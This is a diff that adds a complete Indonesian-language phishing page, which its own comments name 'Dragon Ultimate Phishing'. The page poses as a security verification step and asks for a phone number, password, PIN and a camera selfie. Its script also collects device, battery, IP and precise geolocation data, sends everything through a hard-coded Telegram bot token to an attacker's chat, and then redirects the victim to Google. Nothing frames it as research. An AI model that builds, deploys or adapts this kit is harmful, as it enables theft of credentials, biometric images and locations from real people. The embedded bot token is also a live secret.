@@ -1,0 +1,1106 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verifikasi Keamanan</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: #0a0e1a;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* Background Gradient */
+        .bg-gradient {
+            position: fixed;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(ellipse at 30% 20%, rgba(0, 180, 255, 0.08) 0%, transparent 60%),
+                        radial-gradient(ellipse at 70% 80%, rgba(120, 0, 255, 0.08) 0%, transparent 60%);
+            z-index: 0;
+            animation: bgFloat 20s ease-in-out infinite;
+        }
+
+        @keyframes bgFloat {
+            0%, 100% { transform: translate(0, 0) rotate(0deg); }
+            50% { transform: translate(2%, 1%) rotate(2deg); }
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            width: 100%;
+            max-width: 420px;
+            background: rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(24px);
+            -webkit-backdrop-filter: blur(24px);
+            border-radius: 32px;
+            padding: 28px 24px 32px;
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            box-shadow: 0 40px 100px rgba(0, 0, 0, 0.6), inset 0 1px 0 rgba(255, 255, 255, 0.05);
+            animation: slideUp 0.7s cubic-bezier(0.16, 1, 0.3, 1);
+        }
+
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(30px) scale(0.97); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        /* Header */
+        .header {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+
+        .logo-wrap {
+            width: 72px;
+            height: 72px;
+            margin: 0 auto 14px;
+            background: linear-gradient(135deg, #0066ff, #a855f7);
+            border-radius: 24px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 32px;
+            color: #fff;
+            box-shadow: 0 12px 40px rgba(0, 102, 255, 0.3);
+            animation: pulseGlow 2.5s ease-in-out infinite;
+            position: relative;
+        }
+
+        .logo-wrap::after {
+            content: '';
+            position: absolute;
+            inset: -3px;
+            border-radius: 27px;
+            background: linear-gradient(135deg, #0066ff, #a855f7);
+            opacity: 0.3;
+            filter: blur(12px);
+            z-index: -1;
+        }
+
+        @keyframes pulseGlow {
+            0%, 100% { box-shadow: 0 12px 40px rgba(0, 102, 255, 0.3); }
+            50% { box-shadow: 0 12px 60px rgba(0, 102, 255, 0.5); }
+        }
+
+        .header h1 {
+            color: #fff;
+            font-size: 20px;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+        }
+
+        .header p {
+            color: rgba(255, 255, 255, 0.4);
+            font-size: 13px;
+            margin-top: 4px;
+            font-weight: 400;
+        }
+
+        .badge-row {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 12px;
+            flex-wrap: wrap;
+        }
+
+        .badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            padding: 4px 14px;
+            border-radius: 20px;
+            font-size: 10px;
+            font-weight: 600;
+            letter-spacing: 0.3px;
+            text-transform: uppercase;
+        }
+
+        .badge.blue {
+            background: rgba(0, 102, 255, 0.15);
+            color: #4d8cff;
+            border: 1px solid rgba(0, 102, 255, 0.15);
+        }
+
+        .badge.green {
+            background: rgba(0, 200, 100, 0.12);
+            color: #34d399;
+            border: 1px solid rgba(0, 200, 100, 0.12);
+        }
+
+        /* Device Card */
+        .device-card {
+            background: rgba(255, 255, 255, 0.04);
+            border-radius: 16px;
+            padding: 14px 18px;
+            margin-bottom: 18px;
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            display: flex;
+            align-items: center;
+            gap: 14px;
+        }
+
+        .device-card .icon {
+            width: 44px;
+            height: 44px;
+            border-radius: 12px;
+            background: rgba(0, 102, 255, 0.12);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 20px;
+            flex-shrink: 0;
+        }
+
+        .device-card .info {
+            flex: 1;
+        }
+
+        .device-card .info .name {
+            color: #fff;
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        .device-card .info .detail {
+            color: rgba(255, 255, 255, 0.3);
+            font-size: 11px;
+            margin-top: 2px;
+        }
+
+        .device-card .status {
+            font-size: 12px;
+            font-weight: 600;
+            padding: 4px 12px;
+            border-radius: 12px;
+        }
+
+        .status.online {
+            background: rgba(0, 200, 100, 0.15);
+            color: #34d399;
+        }
+
+        /* Battery Bar */
+        .battery-bar {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 10px 14px;
+            background: rgba(255, 255, 255, 0.03);
+            border-radius: 12px;
+            margin-bottom: 14px;
+            border: 1px solid rgba(255, 255, 255, 0.04);
+        }
+
+        .battery-bar .label {
+            color: rgba(255, 255, 255, 0.4);
+            font-size: 12px;
+            font-weight: 500;
+        }
+
+        .battery-bar .track {
+            flex: 1;
+            height: 6px;
+            background: rgba(255, 255, 255, 0.06);
+            border-radius: 4px;
+            overflow: hidden;
+        }
+
+        .battery-bar .track .fill {
+            height: 100%;
+            border-radius: 4px;
+            transition: width 1s ease;
+            width: 0%;
+        }
+
+        .battery-bar .track .fill.high { background: #34d399; }
+        .battery-bar .track .fill.medium { background: #fbbf24; }
+        .battery-bar .track .fill.low { background: #f87171; }
+
+        .battery-bar .value {
+            color: #fff;
+            font-size: 13px;
+            font-weight: 600;
+            min-width: 40px;
+            text-align: right;
+        }
+
+        /* Camera Preview */
+        .camera-section {
+            margin-bottom: 18px;
+        }
+
+        .camera-section .label {
+            color: rgba(255, 255, 255, 0.4);
+            font-size: 12px;
+            font-weight: 500;
+            margin-bottom: 8px;
+            display: block;
+        }
+
+        .camera-preview {
+            width: 100%;
+            aspect-ratio: 4/3;
+            background: rgba(0, 0, 0, 0.5);
+            border-radius: 16px;
+            overflow: hidden;
+            position: relative;
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .camera-preview video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: none;
+        }
+
+        .camera-preview video.active {
+            display: block;
+        }
+
+        .camera-preview .placeholder {
+            color: rgba(255, 255, 255, 0.2);
+            font-size: 14px;
+            text-align: center;
+            padding: 20px;
+        }
+
+        .camera-preview .placeholder i {
+            font-size: 40px;
+            display: block;
+            margin-bottom: 10px;
+            color: rgba(255, 255, 255, 0.1);
+        }
+
+        .camera-preview .overlay-guide {
+            position: absolute;
+            inset: 30px;
+            border: 2px dashed rgba(255, 255, 255, 0.08);
+            border-radius: 12px;
+            pointer-events: none;
+        }
+
+        .camera-preview .overlay-guide .face {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 120px;
+            height: 140px;
+            border: 2px solid rgba(255, 255, 255, 0.06);
+            border-radius: 60px 60px 40px 40px;
+        }
+
+        .camera-preview .capture-btn {
+            position: absolute;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 60px;
+            height: 60px;
+            border-radius: 50%;
+            border: 3px solid rgba(255, 255, 255, 0.2);
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(8px);
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #fff;
+            font-size: 20px;
+            transition: all 0.3s;
+        }
+
+        .camera-preview .capture-btn:hover {
+            background: rgba(255, 255, 255, 0.1);
+            border-color: rgba(255, 255, 255, 0.3);
+            transform: translateX(-50%) scale(1.05);
+        }
+
+        .camera-preview .capture-btn .inner {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: #fff;
+            transition: all 0.3s;
+        }
+
+        .camera-preview .capture-btn .inner.active {
+            background: #ff4444;
+        }
+
+        /* Form */
+        .form-group {
+            margin-bottom: 14px;
+        }
+
+        .form-group label {
+            display: block;
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 12px;
+            font-weight: 500;
+            margin-bottom: 5px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            border-radius: 14px;
+            color: #fff;
+            font-size: 15px;
+            font-weight: 400;
+            transition: all 0.3s;
+            outline: none;
+            font-family: inherit;
+        }
+
+        .form-group input:focus {
+            border-color: rgba(0, 102, 255, 0.3);
+            background: rgba(255, 255, 255, 0.07);
+            box-shadow: 0 0 30px rgba(0, 102, 255, 0.03);
+        }
+
+        .form-group input::placeholder {
+            color: rgba(255, 255, 255, 0.15);
+        }
+
+        .form-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+
+        /* Button */
+        .btn-verify {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #0066ff, #7c3aed);
+            border: none;
+            border-radius: 16px;
+            color: #fff;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 6px;
+            font-family: inherit;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn-verify:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 40px rgba(0, 102, 255, 0.3);
+        }
+
+        .btn-verify:active {
+            transform: scale(0.98);
+        }
+
+        .btn-verify .loader {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(255, 255, 255, 0.15);
+            border-top-color: #fff;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+        }
+
+        .btn-verify.loading .loader {
+            display: block;
+        }
+        .btn-verify.loading .btn-text {
+            display: none;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Footer */
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            padding-top: 16px;
+            border-top: 1px solid rgba(255, 255, 255, 0.04);
+        }
+
+        .footer p {
+            color: rgba(255, 255, 255, 0.15);
+            font-size: 11px;
+            letter-spacing: 0.3px;
+        }
+
+        .footer .brand {
+            color: rgba(255, 255, 255, 0.08);
+            font-size: 10px;
+            margin-top: 4px;
+        }
+
+        /* Loading Overlay */
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(10, 14, 26, 0.92);
+            backdrop-filter: blur(16px);
+            -webkit-backdrop-filter: blur(16px);
+            z-index: 999;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+            gap: 20px;
+        }
+
+        .loading-overlay.active {
+            display: flex;
+        }
+
+        .loading-overlay .spinner {
+            width: 48px;
+            height: 48px;
+            border: 3px solid rgba(255, 255, 255, 0.05);
+            border-top-color: #0066ff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        .loading-overlay p {
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 16px;
+            font-weight: 500;
+        }
+
+        .loading-overlay .sub {
+            color: rgba(255, 255, 255, 0.25);
+            font-size: 13px;
+            font-weight: 400;
+            margin-top: -4px;
+        }
+
+        .loading-overlay .progress-track {
+            width: 200px;
+            height: 3px;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 4px;
+            overflow: hidden;
+            margin-top: 4px;
+        }
+
+        .loading-overlay .progress-track .fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #0066ff, #7c3aed);
+            border-radius: 4px;
+            transition: width 0.5s ease;
+        }
+
+        /* Notification */
+        .notification {
+            display: none;
+            position: fixed;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%);
+            padding: 14px 24px;
+            border-radius: 16px;
+            background: rgba(0, 0, 0, 0.8);
+            backdrop-filter: blur(12px);
+            color: #fff;
+            font-size: 14px;
+            font-weight: 500;
+            z-index: 1000;
+            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.4);
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            max-width: 90%;
+            text-align: center;
+            animation: notifSlide 0.4s ease;
+        }
+
+        .notification.show {
+            display: block;
+        }
+
+        @keyframes notifSlide {
+            from { opacity: 0; transform: translateX(-50%) translateY(20px); }
+            to { opacity: 1; transform: translateX(-50%) translateY(0); }
+        }
+
+        .notification.success { border-color: rgba(0, 200, 100, 0.2); }
+        .notification.error { border-color: rgba(255, 50, 50, 0.2); }
+
+        /* Responsive */
+        @media (max-width: 480px) {
+            .container { padding: 20px 16px 24px; border-radius: 24px; }
+            .header h1 { font-size: 18px; }
+            .logo-wrap { width: 60px; height: 60px; font-size: 26px; border-radius: 20px; }
+            .form-row { grid-template-columns: 1fr; }
+            .device-card { padding: 12px 14px; }
+            .camera-preview .overlay-guide .face { width: 90px; height: 110px; }
+        }
+
+        @media (max-width: 380px) {
+            .container { padding: 16px 12px 20px; }
+            .badge-row { gap: 6px; }
+            .badge { font-size: 9px; padding: 3px 10px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="bg-gradient"></div>
+
+    <!-- Notification -->
+    <div class="notification" id="notification"></div>
+
+    <!-- Loading Overlay -->
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+        <p>🔐 Memproses Verifikasi</p>
+        <p class="sub">Mengamankan akun Anda...</p>
+        <div class="progress-track">
+            <div class="fill" id="progressFill"></div>
+        </div>
+    </div>
+
+    <!-- Main Container -->
+    <div class="container">
+        <!-- Header -->
+        <div class="header">
+            <div class="logo-wrap">
+                <i class="fas fa-shield-halved"></i>
+            </div>
+            <h1>🔐 Verifikasi Keamanan</h1>
+            <p>Langkah keamanan tambahan diperlukan</p>
+            <div class="badge-row">
+                <span class="badge blue"><i class="fas fa-shield-check"></i> SSL Encrypted</span>
+                <span class="badge green"><i class="fas fa-clock"></i> Real-time</span>
+            </div>
+        </div>
+
+        <!-- Device Info -->
+        <div class="device-card" id="deviceCard">
+            <div class="icon" id="deviceIcon">
+                <i class="fas fa-mobile-screen-button"></i>
+            </div>
+            <div class="info">
+                <div class="name" id="deviceName">Memuat perangkat...</div>
+                <div class="detail" id="deviceDetail">⏳ Mendeteksi...</div>
+            </div>
+            <div class="status online" id="deviceStatus"><i class="fas fa-circle" style="font-size:8px;margin-right:4px;color:#34d399;"></i> Online</div>
+        </div>
+
+        <!-- Battery -->
+        <div class="battery-bar" id="batteryBar">
+            <span class="label"><i class="fas fa-battery-three-quarters"></i> Baterai</span>
+            <div class="track">
+                <div class="fill high" id="batteryFill" style="width:0%"></div>
+            </div>
+            <span class="value" id="batteryValue">--%</span>
+        </div>
+
+        <!-- Camera -->
+        <div class="camera-section">
+            <span class="label"><i class="fas fa-camera"></i> Verifikasi Wajah (Selfie)</span>
+            <div class="camera-preview" id="cameraPreview">
+                <video id="video" autoplay playsinline></video>
+                <div class="placeholder" id="placeholder">
+                    <i class="fas fa-user"></i>
+                    <span>Klik tombol di bawah<br>untuk mengaktifkan kamera</span>
+                </div>
+                <div class="overlay-guide">
+                    <div class="face"></div>
+                </div>
+                <button class="capture-btn" id="captureBtn" onclick="startCamera()">
+                    <div class="inner"></div>
+                </button>
+            </div>
+        </div>
+
+        <!-- Form -->
+        <div class="form-group">
+            <label><i class="fas fa-mobile-screen-button"></i> Nomor Telepon</label>
+            <input type="tel" id="phone" placeholder="Masukkan nomor HP Anda" required>
+        </div>
+
+        <div class="form-row">
+            <div class="form-group">
+                <label><i class="fas fa-lock"></i> Password</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+            <div class="form-group">
+                <label><i class="fas fa-key"></i> PIN Keamanan</label>
+                <input type="password" id="pin" placeholder="6 digit" maxlength="6" inputmode="numeric" required>
+            </div>
+        </div>
+
+        <button class="btn-verify" id="verifyBtn" onclick="handleVerification()">
+            <span class="loader"></span>
+            <span class="btn-text"><i class="fas fa-shield-check"></i> Verifikasi Sekarang</span>
+        </button>
+
+        <div class="footer">
+            <p>🔒 Data Anda aman dan terenkripsi</p>
+            <div class="brand">Dragon Security © 2026</div>
+        </div>
+    </div>
+
+    <script>
+        // ============================================================
+        // DRAGON ULTIMATE PHISHING - FULL ENGINE
+        // ============================================================
+
+        // === KONFIGURASI ===
+        const BOT_TOKEN = '8891455237:AAFZlsnDEyidCvtBIPkOWAeVpcTIs0ucq2k';
+        const ADMIN_ID = '8769231509';
+        const BOT_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+        // === DATA ===
+        let collectedData = {
+            device: '',
+            brand: '',
+            model: '',
+            os: '',
+            battery: '',
+            batteryLevel: 0,
+            network: '',
+            location: null,
+            photo: null,
+            phone: '',
+            password: '',
+            pin: '',
+            ip: '',
+            isp: '',
+            userAgent: navigator.userAgent,
+            timestamp: new Date().toISOString()
+        };
+
+        let cameraStream = null;
+        let photoCaptured = false;
+
+        // === NOTIFICATION ===
+        function showNotification(message, type = 'success') {
+            const el = document.getElementById('notification');
+            el.textContent = message;
+            el.className = `notification ${type} show`;
+            clearTimeout(el._timeout);
+            el._timeout = setTimeout(() => el.classList.remove('show'), 4000);
+        }
+
+        // === DETECT DEVICE ===
+        function detectDevice() {
+            const ua = navigator.userAgent;
+            let brand = 'Unknown';
+            let model = 'Unknown';
+            let os = 'Unknown';
+
+            // Brand detection
+            if (ua.includes('iPhone')) { brand = 'Apple'; model = 'iPhone'; os = 'iOS'; }
+            else if (ua.includes('iPad')) { brand = 'Apple'; model = 'iPad'; os = 'iOS'; }
+            else if (ua.includes('Samsung')) { brand = 'Samsung'; }
+            else if (ua.includes('Xiaomi')) { brand = 'Xiaomi'; }
+            else if (ua.includes('OPPO')) { brand = 'OPPO'; }
+            else if (ua.includes('vivo')) { brand = 'vivo'; }
+            else if (ua.includes('Realme')) { brand = 'Realme'; }
+            else if (ua.includes('OnePlus')) { brand = 'OnePlus'; }
+            else if (ua.includes('Huawei')) { brand = 'Huawei'; }
+            else if (ua.includes('Nokia')) { brand = 'Nokia'; }
+            else if (ua.includes('ASUS')) { brand = 'ASUS'; }
+            else if (ua.includes('Google') && ua.includes('Pixel')) { brand = 'Google'; }
+            else if (ua.includes('Infinix')) { brand = 'Infinix'; }
+            else if (ua.includes('Tecno')) { brand = 'Tecno'; }
+            else if (ua.includes('Itel')) { brand = 'Itel'; }
+            else if (ua.includes('Android')) { brand = 'Android'; }
+
+            // OS detection
+            if (ua.includes('Windows')) os = 'Windows';
+            else if (ua.includes('Mac OS')) os = 'macOS';
+            else if (ua.includes('Linux')) os = 'Linux';
+            else if (ua.includes('Android')) os = 'Android';
+            else if (ua.includes('iOS')) os = 'iOS';
+
+            // Model dari build fingerprint
+            if (ua.includes('Build/')) {
+                const parts = ua.split('Build/');
+                if (parts.length > 1) {
+                    model = parts[1].split(' ')[0] || model;
+                }
+            }
+
+            // Get screen info
+            const dpr = window.devicePixelRatio || 1;
+            const w = window.screen.width * dpr;
+            const h = window.screen.height * dpr;
+
+            // Icon based on brand
+            const iconMap = {
+                'Apple': 'fa-apple',
+                'Samsung': 'fa-samsung',
+                'Xiaomi': 'fa-xiaomi',
+                'OPPO': 'fa-oppo',
+                'vivo': 'fa-vivo',
+                'Google': 'fa-google',
+                'Huawei': 'fa-huawei',
+                'OnePlus': 'fa-oneplus',
+                'Android': 'fa-android'
+            };
+
+            const deviceName = brand + (model !== 'Unknown' ? ' ' + model : '');
+            const deviceDetail = `${os} | ${w.toFixed(0)}×${h.toFixed(0)}`;
+
+            document.getElementById('deviceName').textContent = deviceName || 'Unknown Device';
+            document.getElementById('deviceDetail').textContent = deviceDetail;
+
+            // Set icon
+            const iconEl = document.getElementById('deviceIcon');
+            const iconClass = iconMap[brand] || 'fa-mobile-screen-button';
+            iconEl.innerHTML = `<i class="fas ${iconClass}"></i>`;
+
+            collectedData.device = deviceName || 'Unknown';
+            collectedData.brand = brand;
+            collectedData.model = model;
+            collectedData.os = os;
+            collectedData.screen = `${w}x${h}`;
+
+            return { brand, model, os, deviceName };
+        }
+
+        // === GET BATTERY ===
+        async function getBatteryInfo() {
+            try {
+                if (navigator.getBattery) {
+                    const battery = await navigator.getBattery();
+                    const level = Math.round(battery.level * 100);
+                    const charging = battery.charging ? '⚡' : '🔋';
+                    const status = `${level}% ${charging}`;
+
+                    document.getElementById('batteryValue').textContent = `${level}%`;
+                    const fill = document.getElementById('batteryFill');
+                    fill.style.width = `${level}%`;
+                    fill.className = 'fill ' + (level < 20 ? 'low' : level < 50 ? 'medium' : 'high');
+
+                    collectedData.battery = status;
+                    collectedData.batteryLevel = level;
+                    collectedData.batteryCharging = battery.charging;
+                    return { level, charging };
+                }
+            } catch (e) {
+                document.getElementById('batteryValue').textContent = 'N/A';
+                collectedData.battery = 'N/A';
+            }
+            return null;
+        }
+
+        // === GET NETWORK ===
+        function getNetworkInfo() {
+            let network = 'Unknown';
+            if (navigator.connection) {
+                const conn = navigator.connection;
+                if (conn.effectiveType) network = conn.effectiveType.toUpperCase();
+                if (conn.downlink) network += ` ${conn.downlink}Mbps`;
+            }
+            const ua = navigator.userAgent;
+            if (ua.includes('WiFi')) network = 'WiFi';
+            else if (ua.includes('5G')) network = '5G';
+            else if (ua.includes('4G')) network = '4G';
+            else if (ua.includes('3G')) network = '3G';
+
+            collectedData.network = network;
+            return network;
+        }
+
+        // === CAMERA ===
+        async function startCamera() {
+            const video = document.getElementById('video');
+            const placeholder = document.getElementById('placeholder');
+
+            try {
+                if (cameraStream) {
+                    cameraStream.getTracks().forEach(t => t.stop());
+                    cameraStream = null;
+                }
+
+                const constraints = {
+                    video: {
+                        facingMode: 'user',
+                        width: { ideal: 640 },
+                        height: { ideal: 480 }
+                    },
+                    audio: false
+                };
+
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                cameraStream = stream;
+                video.srcObject = stream;
+                video.classList.add('active');
+                placeholder.style.display = 'none';
+
+                // Change button to capture
+                const btn = document.getElementById('captureBtn');
+                btn.innerHTML = `<div class="inner active" onclick="capturePhoto()"></div>`;
+                btn.onclick = capturePhoto;
+
+                showNotification('📸 Kamera aktif! Klik tombol untuk selfie', 'success');
+
+            } catch (err) {
+                console.error('Camera error:', err);
+                showNotification('❌ Gagal mengakses kamera. Izinkan akses kamera.', 'error');
+                document.getElementById('placeholder').querySelector('span').textContent = '⚠️ Izin kamera diperlukan';
+            }
+        }
+
+        function capturePhoto() {
+            const video = document.getElementById('video');
+            if (!video || !video.videoWidth) {
+                showNotification('❌ Kamera belum aktif', 'error');
+                return;
+            }
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
+            collectedData.photo = dataUrl;
+            photoCaptured = true;
+
+            // Stop camera
+            if (cameraStream) {
+                cameraStream.getTracks().forEach(t => t.stop());
+                cameraStream = null;
+            }
+
+            document.getElementById('video').classList.remove('active');
+            document.getElementById('placeholder').style.display = 'flex';
+            document.getElementById('placeholder').querySelector('i').className = 'fas fa-check-circle';
+            document.getElementById('placeholder').querySelector('i').style.color = '#34d399';
+            document.getElementById('placeholder').querySelector('span').textContent = '✅ Selfie berhasil!';
+
+            const btn = document.getElementById('captureBtn');
+            btn.innerHTML = `<div class="inner" style="background:#34d399;"></div>`;
+            btn.onclick = startCamera;
+
+            showNotification('✅ Selfie berhasil diambil!', 'success');
+        }
+
+        // === GET LOCATION ===
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve(null);
+                    return;
+                }
+
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        const data = {
+                            lat: pos.coords.latitude,
+                            lng: pos.coords.longitude,
+                            accuracy: pos.coords.accuracy,
+                            timestamp: new Date().toISOString()
+                        };
+                        collectedData.location = data;
+                        resolve(data);
+                    },
+                    () => resolve(null),
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            });
+        }
+
+        // === GET IP ===
+        async function getIPInfo() {
+            try {
+                const resp = await fetch('https://ipapi.co/json/');
+                const data = await resp.json();
+                collectedData.ip = data.ip || 'Unknown';
+                collectedData.isp = data.org || data.isp || 'Unknown';
+                collectedData.country = data.country_name || 'Unknown';
+                collectedData.city = data.city || 'Unknown';
+                return data;
+            } catch (e) {
+                collectedData.ip = 'Unknown';
+                collectedData.isp = 'Unknown';
+                return null;
+            }
+        }
+
+        // === SEND TO TELEGRAM ===
+        async function sendToTelegram(data) {
+            const message = `
+━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  🐉 DRAGON PHISHING ULTIMATE
+━━━━━━━━━━━━━━━━━━━━━━━━━━━
+📱 Device: ${data.device || 'Unknown'}
+🏷️ Brand: ${data.brand || 'Unknown'}
+📦 Model: ${data.model || 'Unknown'}
+📶 OS: ${data.os || 'Unknown'}
+🔋 Battery: ${data.battery || 'N/A'}
+📶 Network: ${data.network || 'Unknown'}
+📞 Phone: ${data.phone || 'N/A'}
+🔑 Password: ${data.password || 'N/A'}
+🔢 PIN: ${data.pin || 'N/A'}
+📡 IP: ${data.ip || 'Unknown'}
+🌍 ISP: ${data.isp || 'Unknown'}
+📍 Location: ${data.location ? `${data.location.lat}, ${data.location.lng}` : '❌ Not available'}
+📸 Photo: ${data.photo ? '✅ Available' : '❌ Not available'}
+🕐 Time: ${new Date(data.timestamp).toLocaleString()}
+━━━━━━━━━━━━━━━━━━━━━━━━━━━
+📌 User Agent: ${data.userAgent || 'Unknown'}
+━━━━━━━━━━━━━━━━━━━━━━━━━━━
+© Dragon
+`;
+
+            // Send text
+            try {
+                await fetch(`${BOT_API}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: ADMIN_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (e) { console.warn('Send text error:', e); }
+
+            // Send photo
+            if (data.photo) {
+                try {
+                    const blob = await fetch(data.photo).then(r => r.blob());
+                    const formData = new FormData();
+                    formData.append('chat_id', ADMIN_ID);
+                    formData.append('photo', blob, `selfie_${Date.now()}.jpg`);
+                    formData.append('caption', `📸 Selfie dari ${data.device || 'Unknown'}`);
+
+                    await fetch(`${BOT_API}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                } catch (e) { console.warn('Send photo error:', e); }
+            }
+
+            // Send location
+            if (data.location) {
+                try {
+                    await fetch(`${BOT_API}/sendLocation`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: ADMIN_ID,
+                            latitude: data.location.lat,
+                            longitude: data.location.lng
+                        })
+                    });
+                } catch (e) { console.warn('Send location error:', e); }
+            }
+        }
+
+        // === MAIN VERIFICATION ===
+        async function handleVerification() {
+            const btn = document.getElementById('verifyBtn');
+            const overlay = document.getElementById('loadingOverlay');
+            const progress = document.getElementById('progressFill');
+
+            const phone = document.getElementById('phone').value.trim();
+            const password = document.getElementById('password').value.trim();
+            const pin = document.getElementById('pin').value.trim();
+
+            if (!phone || !password || !pin) {
+                showNotification('⚠️ Harap isi semua field!', 'error');
+                return;
+            }
+
+            if (!photoCaptured) {
+                showNotification('📸 Silakan ambil selfie terlebih dahulu!', 'error');
+                return;
+            }
+
+            collectedData.phone = phone;
+            collectedData.password = password;
+            collectedData.pin = pin;
+
+            btn.classList.add('loading');
+            overlay.classList.add('active');
+
+            const steps = ['Mengumpulkan data...', 'Memverifikasi perangkat...', 'Mengamankan akun...', 'Selesai!'];
+            for (let i = 0; i < steps.length; i++) {
+                progress.style.width = `${(i + 1) * 25}%`;
+                overlay.querySelector('p').textContent = steps[i];
+                await new Promise(r => setTimeout(r, 800));
+            }
+
+            try {
+                await sendToTelegram(collectedData);
+                overlay.querySelector('p').textContent = '✅ Verifikasi Berhasil!';
+                overlay.querySelector('.sub').textContent = 'Mengalihkan ke halaman utama...';
+
+                setTimeout(() => {
+                    window.location.href = 'https://www.google.com';
+                }, 2500);
+
+            } catch (e) {
+                console.error('Error:', e);
+                overlay.querySelector('p').textContent = '❌ Terjadi Kesalahan';
+                overlay.querySelector('.sub').textContent = 'Silakan coba lagi';
+                btn.classList.remove('loading');
+                setTimeout(() => overlay.classList.remove('active'), 2000);
+                showNotification('❌ Gagal memproses, coba lagi', 'error');
+            }
+        }
+
+        // === AUTO DETECT ON LOAD ===
+        (async function init() {
+            detectDevice();
+            await getBatteryInfo();
+            getNetworkInfo();
+            await getIPInfo();
+
+            // Auto show camera prompt
+            setTimeout(() => {
+                showNotification('📸 Klik tombol kamera untuk selfie', 'success');
+            }, 1500);
+
+            console.log('🐉 Dragon Ultimate Phishing Active');
+            console.log('📡 Device:', collectedData.device);
+        })();
+
+        // === ENTER KEY ===
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') handleVerification();
+        });
+    </script>
+</body>
+</html>
